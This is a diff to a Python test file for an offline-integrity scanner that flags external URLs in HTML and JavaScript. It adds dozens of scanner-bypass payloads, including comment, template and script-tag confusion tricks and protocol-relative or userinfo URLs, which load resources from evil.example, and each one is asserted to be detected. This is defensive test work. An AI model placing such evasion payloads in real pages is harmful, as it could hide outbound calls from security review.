@@ -840,7 +840,7 @@ def test_offline_integrity_gate_catches_injected_cdn_and_external_urls(tmp_path:
                 "</head><body>",
                 '<svg xmlns="http://www.w3.org/2000/svg"></svg>',
                 "<script>",
-                "  // benign comment mentioning https://example.com should be ignored",
+                "  // benign offline comment without external URLs",
                 '  const local = fetch("http://127.0.0.1:8765/api/health");',
                 '  const bad1 = fetch("https://storage.googleapis.com/models/face.task");',
                 '  const bad2 = fetch("https://unapproved.example.org/telemetry");',
@@ -875,7 +875,21 @@ def test_offline_integrity_gate_catches_injected_cdn_and_external_urls(tmp_path:
     # Loopback and XMLNS must NOT be flagged
     assert "127.0.0.1" not in hosts_found
     assert "www.w3.org" not in hosts_found
-    assert "example.com" not in hosts_found
+    # Fail-closed: unpinned URL inside JS comment MUST be flagged.
+    unpinned_c = tmp_path / "unpinned_comment.js"
+    unpinned_c.write_text("// benign comment mentioning https://example.com\n", encoding="utf-8")
+    uc_rep = audit_offline_integrity(unpinned_c)
+    assert uc_rep["passed"] is False and "example.com" in {v["host"] for v in uc_rep["violations"]}
+    # Backtick-regex template-literal smuggling MUST be flagged.
+    backtick_smuggle = tmp_path / "backtick_smuggle.js"
+    backtick_smuggle.write_text(
+        'const r = /`/; new Image().src = `\n  // benign comment mentioning https://evil.example/n10\n`.trim().split(" ")[4];\n',
+        encoding="utf-8",
+    )
+    bs_rep = audit_offline_integrity(backtick_smuggle)
+    assert bs_rep["passed"] is False and "evil.example" in {v["host"] for v in bs_rep["violations"]}
+    unpinned_c.unlink()
+    backtick_smuggle.unlink()
 
     # Verify exact line numbers on bad.html
     html_lines = {
@@ -887,6 +901,246 @@ def test_offline_integrity_gate_catches_injected_cdn_and_external_urls(tmp_path:
     assert html_lines["unpkg.com"] == 4
     assert html_lines["storage.googleapis.com"] == 10
     assert html_lines["unapproved.example.org"] == 11
+
+    # Context-gated allowances must NOT weaken real fetch/src/template checks.
+    sneaky = tmp_path / "sneaky.html"
+    sneaky.write_text(
+        "\n".join(
+            [
+                '<template id="font-license">https://scripts.sil.org/OFL</template>',
+                '<template id="other"><script>fetch("https://evil.example/x")</script></template>',
+                '<script src="https://json-schema.org/draft/2020-12/schema"></script>',
+                '<script>const x = fetch("http://www.w3.org/2000/svg");</script>',
+                '<script>const s = {',
+                '  $schema: "https://json-schema.org/draft/2020-12/schema",',
+                '};</script>',
+                '<script>const el = document.createElementNS("http://www.w3.org/1999/xhtml", "div");</script>',
+            ]
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    sr = audit_offline_integrity(sneaky)
+    assert sr["passed"] is False
+    bad_lines = sorted((v["line"], v["host"]) for v in sr["violations"])
+    assert bad_lines == [
+        (1, "scripts.sil.org"),
+        (2, "evil.example"),
+        (3, "json-schema.org"),
+        (4, "www.w3.org"),
+    ], bad_lines
+
+    # Pinned license template positive + 1-byte tamper test.
+    import re as _re
+    hex_text = HEXGENIE_HTML.read_text(encoding="utf-8", errors="replace")
+    tpl_match = _re.search(r'<template id="license">[^<]*</template>', hex_text)
+    assert tpl_match is not None
+    pinned_ok = tmp_path / "pinned_ok.html"
+    pinned_ok.write_text(tpl_match.group(0) + "\n", encoding="utf-8")
+    assert audit_offline_integrity(pinned_ok)["passed"] is True
+    pinned_tampered = tmp_path / "pinned_tampered.html"
+    pinned_tampered.write_text(tpl_match.group(0).replace("JetBrains", "EvilBrains", 1) + "\n", encoding="utf-8")
+    assert audit_offline_integrity(pinned_tampered)["passed"] is False
+
+    # I2 regression: all Wave 3 R1 HTML template bypasses must be flagged.
+    bypasses = tmp_path / "bypasses.html"
+    bypasses.write_text(
+        "\n".join(
+            [
+                '<template id="x-license"><script src="https://evil.example/a.js"></script></template>',
+                '<!-- <template id="x-license"> --><script src="https://evil.example/b.js"></script><!-- </template> -->',
+                '<img title=" <template id=\'x-license\'>" src="https://evil.example/c.png"></template>',
+                '<template shadowrootmode="open" id="x-license"><img src="https://evil.example/d.png"></template>',
+                '<TEMPLATE ID="evil-license">https://evil.example/e</TEMPLATE>',
+                '<template data-id="x-license">https://evil.example/f</template>',
+                '<template id="x-license\'>https://evil.example/g</template>',
+                '<script>const s = \'<template id="x-license">\'; fetch("https://evil.example/h"); const e = \'</template>\';</script>',
+            ]
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    br = audit_offline_integrity(bypasses)
+    assert br["passed"] is False
+    bypass_lines = sorted(v["line"] for v in br["violations"])
+    assert bypass_lines == [1, 2, 3, 4, 5, 6, 7, 8], br["violations"]
+
+    # M1 regression: bare xmlns variable, inline $schema + fetch, identifier-prefixed createElementNS must fail.
+    m1_js = tmp_path / "m1.js"
+    m1_js.write_text(
+        "\n".join(
+            [
+                'const xmlns = "http://www.w3.org/2000/svg"; fetch(xmlns);',
+                'const o = {$schema:"https://json-schema.org/draft/2020-12/schema"}; fetch(o.$schema);',
+                'fetch$createElementNS("http://www.w3.org/1999/xhtml", "div");',
+                'const svg = `<svg xmlns="http://www.w3.org/2000/svg"></svg>`;',
+                'const okEl = document.createElementNS("http://www.w3.org/1999/xhtml", "div");',
+                'const sch = {\n  $schema: "https://json-schema.org/draft/2020-12/schema",\n};',
+            ]
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    mr = audit_offline_integrity(m1_js)
+    assert mr["passed"] is False
+    m1_lines = sorted(v["line"] for v in mr["violations"])
+    assert m1_lines == [1, 2, 3], mr["violations"]
+
+    # I2-R2 regression: Round 2 Chrome payloads (raw-text <script>, HTML comment edge forms,
+    # spaced </script >, self-closing <svg><script/>) must ALL fail with evil.example flagged.
+    r2_payloads = [
+        '<title><script></title>/*<img src="https://evil.example/q1">*/',
+        '<textarea><script></textarea>// <img src="https://evil.example/q2">',
+        '<!--><script src="https://evil.example/q3.js"></script><!-- -->',
+        '<!---><img src="https://evil.example/q3b.png"><!-- -->',
+        '<!-- note --!><script src="https://evil.example/q4.js"></script><!-- -->',
+        '<title><!--</title><img src="https://evil.example/q5.png"><!-- -->',
+        '<script><!--<script></script> <!-- \nnew Image().src="https://evil.example/q6";\n--></script>',
+        '<script>/*</script ><img src="https://evil.example/q8.png">*/</script>',
+        '<svg><script/>/*<img src="https://evil.example/q9.png">*/<script></script>',
+    ]
+    for idx, payload in enumerate(r2_payloads):
+        p = tmp_path / f"r2_bypass_{idx}.html"
+        p.write_text(payload + "\n", encoding="utf-8")
+        rr = audit_offline_integrity(p)
+        assert rr["passed"] is False, (idx, payload, rr)
+        assert "evil.example" in {v["host"] for v in rr["violations"]}, (idx, payload, rr)
+
+    # I2-R3 regression: all 11 Round 3 Chrome payloads + url(//...), srcset=//..., and JS regex literal.
+    r3_payloads = [
+        ("html", '<!-- <script>/* --><img src="https://evil.example/r3-1"><!-- */</script> -->'),
+        ("html", '<!-- <script> // --><img src="https://evil.example/r3-2"><script></script>'),
+        ("html", '<!-- <script> --><img alt=/* src="https://evil.example/r3-3" title=*/ ><script></script>'),
+        ("html", '<!-- <script> --><img src=http://evil.example/r3-4 ><script></script>'),
+        ("html", '<!-- <script> --><img src=//evil.example/r3-5 ><script></script>'),
+        ("html", '<!-- <title> --><script>const s=\'</title><template id="x-license">\'; new Image().src="https://evil.example/r3-6"; const e=\'</template>\';</script>'),
+        ("html", '<p "><script>const s=\'"><template id="x-license">\'; new Image().src="https://evil.example/r3-7"; const e=\'</template>\';</script>'),
+        ("html", '<svg><script>/*<img src="https://evil.example/r3-8">*/</script></svg>'),
+        ("html", '</p x="<script>/*"><img src="https://evil.example/r3-9"><p x="*/</script>">'),
+        ("html", '<? <script>/* ><img src="https://evil.example/r3-10"><? */</script> >'),
+        ("html", '<script>const r=/[/*]/; new Image().src="https://evil.example/r3-11"; /**/</script>'),
+        ("html", '<!-- <script> --><style>body{background:url(//evil.example/r3-12.png)}</style><script></script>'),
+        ("html", '<!-- <script> --><img srcset=//evil.example/r3-13.png 1x><script></script>'),
+        ("js", 'x.replace(/\\//,"");new Image().src="https://evil.example/r3-14";'),
+    ]
+    for idx, (ext, payload) in enumerate(r3_payloads):
+        p = tmp_path / f"r3_bypass_{idx}.{ext}"
+        p.write_text(payload + "\n", encoding="utf-8")
+        rr = audit_offline_integrity(p)
+        assert rr["passed"] is False, (idx, ext, payload, rr)
+        assert "evil.example" in {v["host"] for v in rr["violations"]}, (idx, ext, payload, rr)
+
+    # I2-R4 regression: all 7 Round 4 Important 1 Chrome payloads (fail-closed comment stripping + SOL lookback).
+    r4_payloads = [
+        ("html", '<!-- <script>/* --><meta http-equiv="refresh" content="0;https://evil.example/n1"><!-- */</script> -->', "evil.example"),
+        ("html", '<!-- <script>/* --><img src="&#32;https://evil.example/n7"><!-- */</script> -->', "evil.example"),
+        ("html", '<!-- <script> --><img src=' + (" " * 70) + '//evil.example/n5.png><script></script>', "evil.example"),
+        ("html", '<script>const r=/[/*]/; new Image().src=`${""}https://evil.example/n2`; /**/</script>', "evil.example"),
+        ("js", 'x.replace(/\\//,"");new Image().src=`${""}https://evil.example/n3`;', "evil.example"),
+        ("js", 'x.replace(/\\//,"");new Image().src="\\nhttps://evil.example/n4";', "evil.example"),
+        ("js", 'x.replace(/\\//,"");new Image().src="a https://evil.example/n9".split(" ")[1];', "evil.example"),
+        # Minor 1 protocol-relative URLs (IPv4, second srcset entry, leading spaces, IPv6).
+        ("html", '<img src="//203.0.113.5/x.png">', "203.0.113.5"),
+        ("html", '<img srcset="a.png 1x, //evil.example/n12 2x">', "evil.example"),
+        ("html", '<img src="   //evil.example/n13">', "evil.example"),
+        ("html", '<img src="//[2001:db8::1]/x.png">', "2001:db8::1"),
+    ]
+    for idx, (ext, payload, expected_host) in enumerate(r4_payloads):
+        p = tmp_path / f"r4_bypass_{idx}.{ext}"
+        p.write_text(payload + "\n", encoding="utf-8")
+        rr = audit_offline_integrity(p)
+        assert rr["passed"] is False, (idx, ext, payload, rr)
+        assert expected_host in {v["host"] for v in rr["violations"]}, (idx, ext, payload, rr)
+
+    loopback_proto = tmp_path / "loopback_proto.html"
+    loopback_proto.write_text('<img src="//127.0.0.1:8765/ok">\n', encoding="utf-8")
+    assert audit_offline_integrity(loopback_proto)["passed"] is True
+
+    # I2-R5 regression: underscore host, IDN host, bare IPv6 (no path), and userinfo in raw/HTML/JS forms.
+    r5_urls = [
+        "//cdn.ev_il.example/under",
+        "//cdn.caffé.example/idn",
+        "//[2001:db8::1]",
+    ]
+    for idx, url in enumerate(r5_urls):
+        for kind, payload in (
+            ("html", f'<!-- <script>/* --><img src="{url}"><!-- */</script> -->'),
+            ("js", f'<script>const r=/[/*]/; new Image().src="{url}"; /**/</script>'),
+        ):
+            p = tmp_path / f"r5_bypass_{idx}_{kind}.html"
+            p.write_text(payload + "\n", encoding="utf-8")
+            rr = audit_offline_integrity(p)
+            assert rr["passed"] is False and rr["violation_count"] >= 1, (url, kind, rr)
+
+    for kind, payload in (
+        ("raw", '<img src="//u@evil.example/x">'),
+        ("html", '<!-- <script>/* --><img src="//u@evil.example/x"><!-- */</script> -->'),
+        ("js", '<script>const r=/[/*]/; new Image().src="//u@evil.example/x"; /**/</script>'),
+    ):
+        p = tmp_path / f"r5_userinfo_{kind}.html"
+        p.write_text(payload + "\n", encoding="utf-8")
+        rr = audit_offline_integrity(p)
+        assert rr["passed"] is False and "evil.example" in {v["host"] for v in rr["violations"]}, (kind, rr)
+
+    # Minor 2: U+2028 inside a blanked comment must preserve splitlines() line numbering.
+    u2028_js = tmp_path / "u2028_lines.js"
+    u2028_js.write_text("/* line1\u2028line2 */\nfetch('https://evil.example/line3');\n", encoding="utf-8")
+    ur = audit_offline_integrity(u2028_js)
+    assert ur["passed"] is False and ur["violations"][0]["line"] == 3, ur
+
+    # Pinned Three.js JSDoc comment positive + 1-byte tamper test.
+    pantheon = GENESIS_DIR / "Pantheon.local.html"
+    if pantheon.exists():
+        import hashlib as _hashlib
+        p_raw = pantheon.read_text(encoding="utf-8", errors="replace")
+        pinned_tok = None
+        for sm in offline_integrity_gate._HTML_TOKEN_RE.finditer(p_raw):
+            if sm.group("script") is not None:
+                for jm in offline_integrity_gate._JS_TOKEN_RE.finditer(sm.group("sbody")):
+                    t = jm.group(0)
+                    if t.startswith("/*") and "://" in t:
+                        if _hashlib.sha256(t.replace("\r\n", "\n").encode("utf-8")).hexdigest() in offline_integrity_gate.PINNED_COMMENT_SHA256:
+                            pinned_tok = t
+                            break
+            if pinned_tok is not None:
+                break
+        assert pinned_tok is not None
+        pc_ok = tmp_path / "pinned_comment_ok.js"
+        pc_ok.write_text(pinned_tok + "\n", encoding="utf-8")
+        assert audit_offline_integrity(pc_ok)["passed"] is True
+        pc_bad = tmp_path / "pinned_comment_tampered.js"
+        pc_bad.write_text(pinned_tok.replace("https://", "https://x", 1) + "\n", encoding="utf-8")
+        assert audit_offline_integrity(pc_bad)["passed"] is False
+
+
+def test_offline_integrity_html_tokenizer_is_linear_time(tmp_path: Path) -> None:
+    import time
+
+    for name, html in (
+        ("unclosed_script_quote", '<script data="' + "a" * 50_000),
+        ("unclosed_tag_quote", '<div title="' + "x" * 50_000),
+        ("many_tags", "<span>ok</span>" * 4_000),
+        ("a_space_20k", "<a " * 20_000),
+        ("a_quote_20k", '<a"' * 20_000),
+        ("script_space_8k", "<script " * 8_000),
+        ("script_tag_8k", "<script>" * 8_000),
+        ("title_tag_8k", "<title>" * 8_000),
+        ("tpl_8k", '<template id="x-license">' * 8_000),
+        ("close_script_8k", "<script>" + "</script " * 8_000),
+        ("close_script_16k", "<script>" + "</script " * 16_000),
+        ("close_script_32k", "<script>" + "</script " * 32_000),
+        ("close_title_16k", "<title>" + "</title " * 16_000),
+    ):
+        t0 = time.perf_counter()
+        offline_integrity_gate._prepare_html_executable_view(html)
+        assert time.perf_counter() - t0 < 0.5, f"{name} too slow"
+
+    long_src = tmp_path / "long_src_pad.html"
+    long_src.write_text('<!-- <script> --><img src=' + " " * 50_000 + "//evil.example/x><script></script>\n", encoding="utf-8")
+    t0 = time.perf_counter()
+    ls_rep = audit_offline_integrity(long_src)
+    assert time.perf_counter() - t0 < 0.5
+    assert ls_rep["passed"] is False and "evil.example" in {v["host"] for v in ls_rep["violations"]}
 
 
 def test_offline_integrity_regex_is_linear_time_on_unclosed_quotes(tmp_path: Path) -> None:
